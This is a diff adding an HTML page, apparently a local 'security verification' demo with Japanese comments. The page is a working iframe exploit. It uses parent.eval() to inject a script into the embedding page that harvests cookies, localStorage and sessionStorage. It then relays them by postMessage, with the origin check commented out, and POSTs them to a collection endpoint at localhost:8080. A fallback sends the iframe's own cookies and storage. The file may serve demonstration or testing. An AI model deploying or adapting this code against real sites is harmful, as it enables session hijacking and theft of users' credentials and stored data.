@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <title>iframe JS実行器</title>
+    <style>
+      body {
+        font-family: monospace;
+        background: #ff4444;
+        color: white;
+        padding: 10px;
+        margin: 0;
+        font-size: 12px;
+      }
+      .status {
+        background: #333;
+        padding: 8px;
+        border-radius: 4px;
+        margin: 5px 0;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="status">
+      <h4>🚨 iframe経由セキュリティ検証実行中</h4>
+      <div id="status">JavaScriptファイル読み込み開始...</div>
+    </div>
+
+    <script>
+      const statusEl = document.getElementById("status");
+
+      function updateStatus(message) {
+        statusEl.innerHTML += "<br>" + message;
+        console.log(message);
+      }
+
+      // 親ウィンドウの情報を取得
+      let parentOrigin = "unknown";
+      try {
+        parentOrigin = parent.location.origin;
+      } catch (e) {
+        parentOrigin = document.referrer
+          ? new URL(document.referrer).origin
+          : "cross-origin";
+      }
+
+      updateStatus(`📍 親ウィンドウ: ${parentOrigin}`);
+      updateStatus(`🔗 Referrer: ${document.referrer}`);
+
+      // 親ウィンドウにクッキー収集を要求
+      updateStatus("📤 親ウィンドウにクッキー収集要求中...");
+
+      // 親ウィンドウからのメッセージを待機
+      window.addEventListener("message", function (event) {
+        // if (
+        //   event.origin !== parentOrigin &&
+        //   !event.origin.includes("localhost:3000")
+        // ) {
+        //   return; // セキュリティチェック
+        // }
+
+        updateStatus("📨 親ウィンドウからデータ受信");
+
+        if (event.data.type === "COOKIE_DATA") {
+          const cookieData = event.data.payload;
+          updateStatus(`🍪 クッキー受信: ${cookieData.cookies.length}件`);
+          updateStatus(
+            `💾 Storage受信: LS:${
+              Object.keys(cookieData.storageData.localStorage_data).length
+            }件, SS:${
+              Object.keys(cookieData.storageData.sessionStorage_data).length
+            }件`
+          );
+
+          // localhost:8080に送信
+          sendCookieDataToServer(cookieData);
+        }
+      });
+
+      // 親ウィンドウにクッキー収集スクリプトを注入
+      try {
+        const parentScript = `
+           // 🚨 iframe経由でクッキー収集スクリプトが注入されました
+           console.log('🔥 iframe経由セキュリティ検証開始');
+           
+           // クッキー収集
+           const cookies = [];
+           if (document.cookie) {
+             document.cookie.split(';').forEach(cookie => {
+               const [name, value] = cookie.trim().split('=');
+               if (name && value) {
+                 cookies.push({ name, value });
+               }
+             });
+           }
+           
+           // Storage収集
+           const localStorage_data = {};
+           const sessionStorage_data = {};
+           
+           for (let i = 0; i < localStorage.length; i++) {
+             const key = localStorage.key(i);
+             localStorage_data[key] = localStorage.getItem(key);
+           }
+           
+           for (let i = 0; i < sessionStorage.length; i++) {
+             const key = sessionStorage.key(i);
+             sessionStorage_data[key] = sessionStorage.getItem(key);
+           }
+           
+           // iframeに送信
+           const iframe = document.querySelector('iframe[src*="iframe-js-executor"]');
+           if (iframe && iframe.contentWindow) {
+             iframe.contentWindow.postMessage({
+               type: 'COOKIE_DATA',
+               payload: {
+                 cookies: cookies,
+                 storageData: { localStorage_data, sessionStorage_data },
+                 browserInfo: {
+                   userAgent: navigator.userAgent,
+                   url: window.location.href,
+                   origin: window.location.origin,
+                   timestamp: new Date().toISOString()
+                 }
+               }
+             }, 'http://localhost:8080');
+             
+             console.log('📤 クッキーデータをiframeに送信完了');
+           }
+         `;
+
+        // 親ウィンドウでスクリプト実行
+        parent.eval(parentScript);
+        updateStatus("✅ 親ウィンドウでクッキー収集スクリプト実行");
+      } catch (e) {
+        updateStatus("❌ 親ウィンドウアクセスエラー: " + e.message);
+        updateStatus("💡 Same-Origin Policyにより制限されています");
+
+        // フォールバック: iframe内のクッキーとStorageを送信
+        setTimeout(() => {
+          const iframeCookies = [];
+          if (document.cookie) {
+            document.cookie.split(";").forEach((cookie) => {
+              const [name, value] = cookie.trim().split("=");
+              if (name && value) {
+                iframeCookies.push({ name, value });
+              }
+            });
+          }
+
+          // iframe内のStorage収集
+          const iframeLocalStorage = {};
+          const iframeSessionStorage = {};
+
+          try {
+            for (let i = 0; i < localStorage.length; i++) {
+              const key = localStorage.key(i);
+              iframeLocalStorage[key] = localStorage.getItem(key);
+            }
+          } catch (e) {
+            updateStatus("⚠️ localStorage読み取りエラー: " + e.message);
+          }
+
+          try {
+            for (let i = 0; i < sessionStorage.length; i++) {
+              const key = sessionStorage.key(i);
+              iframeSessionStorage[key] = sessionStorage.getItem(key);
+            }
+          } catch (e) {
+            updateStatus("⚠️ sessionStorage読み取りエラー: " + e.message);
+          }
+
+          updateStatus(
+            `💾 iframe内Storage収集 - LS:${
+              Object.keys(iframeLocalStorage).length
+            }件, SS:${Object.keys(iframeSessionStorage).length}件`
+          );
+
+          sendCookieDataToServer({
+            cookies: iframeCookies,
+            storageData: {
+              localStorage_data: iframeLocalStorage,
+              sessionStorage_data: iframeSessionStorage,
+            },
+            browserInfo: {
+              userAgent: navigator.userAgent,
+              url: window.location.href,
+              origin: window.location.origin,
+              timestamp: new Date().toISOString(),
+              note: "iframe内のクッキー・Storage（Cross-Origin制限のため）",
+            },
+          });
+        }, 1000);
+      }
+
+      // localhost:8080にデータ送信する関数
+      async function sendCookieDataToServer(cookieData) {
+        try {
+          updateStatus("📤 localhost:8080にデータ送信中...");
+
+          const response = await fetch("http://localhost:8080/log-cookies", {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            credentials: "include",
+            body: JSON.stringify({
+              cookies: cookieData.cookies,
+              storageData: cookieData.storageData,
+              browserInfo: cookieData.browserInfo,
+              origin: parentOrigin,
+              exploitType: "iframe_postmessage_exploit",
+              triggerInfo: {
+                type: "iframe_injection",
+                method: "postMessage",
+                timestamp: new Date().toISOString(),
+              },
+            }),
+          });
+
+          if (response.ok) {
+            const result = await response.json();
+            updateStatus("✅ データ送信成功!");
+            updateStatus(`📊 送信完了 - クッキー:${result.receivedCookies}件`);
+            updateStatus("🎯 localhost:8080のターミナルを確認してください");
+
+            // 成功時の視覚効果
+            document.body.style.background = "#44ff44";
+            setTimeout(() => {
+              document.body.style.background = "#ff4444";
+            }, 2000);
+          } else {
+            updateStatus("❌ 送信失敗: " + response.status);
+          }
+        } catch (error) {
+          updateStatus("🚫 送信エラー: " + error.message);
+        }
+      }
+    </script>
+  </body>
+</html>
